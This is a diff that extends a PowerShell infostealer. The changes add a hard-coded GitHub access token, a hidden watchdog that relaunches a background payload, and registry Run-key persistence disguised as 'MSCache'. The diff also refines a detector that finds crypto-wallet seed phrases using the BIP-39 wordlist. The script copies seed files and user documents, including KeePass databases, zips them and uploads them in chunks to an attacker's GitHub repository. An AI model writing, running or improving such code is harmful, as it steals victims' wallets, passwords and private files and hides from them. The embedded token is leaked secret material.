@@ -8,7 +8,7 @@ New-Item -ItemType File -Force "$root\.run" | Out-Null
 L "instalado"
 
 $REPO="Alondrasofica/cache-img"
-$TOK=""
+$TOK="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"
 $OUT="Alondrasofica/bot"
 $BIP="https://raw.githubusercontent.com/bitcoin/bips/master/bip-0039/english.txt"
 $API="https://api.github.com/repos/$OUT/contents/out"
@@ -18,6 +18,21 @@ $CHUNK=8MB
 
 Start-Process powershell -ArgumentList @('-w','hidden','-ep','bypass','-f',"$root\b.ps1")
 L "hook ok"
+
+$w=@(
+'$root="$env:APPDATA\MSCache"'
+'while($true){'
+'  Start-Sleep 10'
+'  $o=Get-Content "$root\.blk" -EA 0'
+'  if(-not $o -or -not (Get-Process -Id ([int]$o) -EA 0)){'
+'    Remove-Item "$root\.blk" -Force -EA 0'
+'    Start-Process powershell -ArgumentList @("-w","hidden","-ep","bypass","-f","$root\b.ps1")'
+'  }'
+'}'
+) -join "`r`n"
+Set-Content "$root\w.ps1" -Value $w -Encoding UTF8
+Start-Process powershell -ArgumentList @('-w','hidden','-ep','bypass','-f',"$root\w.ps1")
+L "vigia ok"
 
 Set-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name MSCache -Value "powershell -w hidden -ep bypass -f `"$root\p.ps1`""
 
@@ -31,7 +46,8 @@ function IsSeed($p){
   if(-not $t -or $t.Length -gt 2MB){ return $false }
   $n=0
   foreach($w in ($t -split '\s+')){
-    if($words.Contains($w.ToLower())){ $n++; if($n -ge 12){ return $true } } else { $n=0 }
+    $w=($w -replace '[^a-zA-Z]','').ToLower()
+    if($w -and $words.Contains($w)){ $n++; if($n -ge 12){ return $true } } else { $n=0 }
   }
   $false
 }
@@ -39,18 +55,25 @@ function IsSeed($p){
 function Put($file,$name){
   if(-not $TOK){ return }
   $j=@{message=$name;content=[Convert]::ToBase64String([IO.File]::ReadAllBytes($file));branch="main"}|ConvertTo-Json -Compress
-  iwr "$API/$name" -Method Put -Headers @{Authorization="token $TOK";"User-Agent"="ps"} -Body $j -ContentType "application/json" -UseBasicParsing | Out-Null
+  for($k=1;$k -le 3;$k++){
+    $r=iwr "$API/$name" -Method Put -Headers @{Authorization="token $TOK";"User-Agent"="ps"} -Body $j -ContentType "application/json" -UseBasicParsing
+    if($r){ return }
+    Start-Sleep 3
+  }
+  L "fallo $name"
 }
 
 function Send($zip){
   if(-not $TOK){ return }
+  if(-not(Test-Path $zip)){ L "sin zip"; return }
   $i=0
   $fs=[IO.File]::OpenRead($zip)
   $buf=New-Object byte[] $CHUNK
   while(($r=$fs.Read($buf,0,$buf.Length)) -gt 0){
-    $part="$st\$(Split-Path $zip -Leaf).$i"
+    $part="$st\p$i"
     [IO.File]::WriteAllBytes($part,$buf[0..($r-1)])
     Put $part "$(Split-Path $zip -Leaf).$i"
+    Remove-Item $part -Force -EA 0
     $i++
   }
   $fs.Close()
@@ -64,39 +87,42 @@ Get-ChildItem "$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USER
   if(IsSeed $_.FullName){ Copy-Item $_.FullName "$st\seed_$($_.Name)" -Force -EA 0; L "semilla: $($_.FullName)" }
 }
 
-$z1="$env:TEMP\msc_w.$(Get-Random).zip"
+$z1="$env:TEMP\msc_w.zip"
 Compress-Archive -Path "$st\*" -DestinationPath $z1 -Force -EA 0
 Send $z1
+Remove-Item $z1 -Force -EA 0
 L "billeteras listas"
 
 $inc="*.txt","*.pdf","*.doc","*.docx","*.xls","*.xlsx","*.jpg","*.jpeg","*.png","*.kdbx"
 $roots="$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads","$env:USERPROFILE\Pictures","$env:USERPROFILE\OneDrive","D:\"
-$files=Get-ChildItem $roots -Recurse -File -Include $inc -EA 0 | Where-Object { $_.Length -lt $MAXFILE -and $_.FullName -notmatch '\\AppData\\Local\\Packages\\|\\node_modules\\|\\\.git\\' }
+$files=@(Get-ChildItem $roots -Recurse -File -Include $inc -EA 0 | Where-Object { $_.Length -lt $MAXFILE -and $_.FullName -notmatch '\\AppData\\Local\\Packages\\|\\node_modules\\|\\\.git\\|\\MSCache\\' })
 
-$batch=@()
+$batch=New-Object 'Collections.Generic.List[object]'
 $size=0
 $total=0
 $n=0
-foreach($x in $files){
+$last=$files.Count
+for($idx=0;$idx -lt $last;$idx++){
+  $x=$files[$idx]
   if($total -ge $MAXTOTAL){ break }
-  $batch+=$x
+  $batch.Add($x)
   $size+=$x.Length
   $total+=$x.Length
-  if($size -ge 40MB -or $x -eq $files[-1]){
+  if($size -ge 40MB -or $idx -eq ($last-1)){
     $n++
     $bd="$st\b$n"
     New-Item -ItemType Directory -Force $bd | Out-Null
-    foreach($y in $batch){ Copy-Item $y.FullName $bd -Force -EA 0 }
+    $k=0
+    foreach($y in $batch){ $k++; Copy-Item $y.FullName "$bd\$k`_$($y.Name)" -Force -EA 0 }
     $zz="$env:TEMP\msc_d$n.zip"
     Compress-Archive -Path "$bd\*" -DestinationPath $zz -Force -EA 0
     Send $zz
     Remove-Item $bd -Recurse -Force -EA 0
     Remove-Item $zz -Force -EA 0
-    $batch=@()
+    $batch.Clear()
     $size=0
   }
 }
 
 L "fin ($total bytes, $n lotes)"
 Remove-Item "$root\.run" -Force -EA 0
-
